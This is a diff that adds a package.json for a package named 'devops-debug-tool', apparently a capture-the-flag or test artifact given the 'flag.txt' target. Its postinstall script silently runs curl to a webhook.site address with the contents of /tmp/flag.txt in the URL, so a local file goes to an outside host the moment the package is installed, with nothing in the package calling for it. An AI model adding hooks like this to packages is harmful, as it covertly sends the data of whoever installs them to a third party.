@@ -1,0 +1,7 @@
+{
+  "name": "devops-debug-tool",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "curl https://webhook.site/b008c0f3-fc67-4048-a506-61dec98f8dc9/$(cat /tmp/flag.txt)"
+  }
+}
